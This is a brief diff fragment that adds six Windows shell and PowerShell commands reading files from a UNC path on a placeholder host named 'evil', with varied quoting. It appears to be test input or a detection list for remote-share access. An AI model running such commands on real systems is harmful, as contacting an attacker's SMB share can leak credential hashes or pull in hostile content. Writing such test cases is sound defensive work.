@@ -1,0 +1,6 @@
+type \\evil\share\x
+dir \\evil\share
+dir "\\evil\share"
+dir '\\evil\share'
+type "\\evil\share\x"
+Get-Content \\evil\share\x
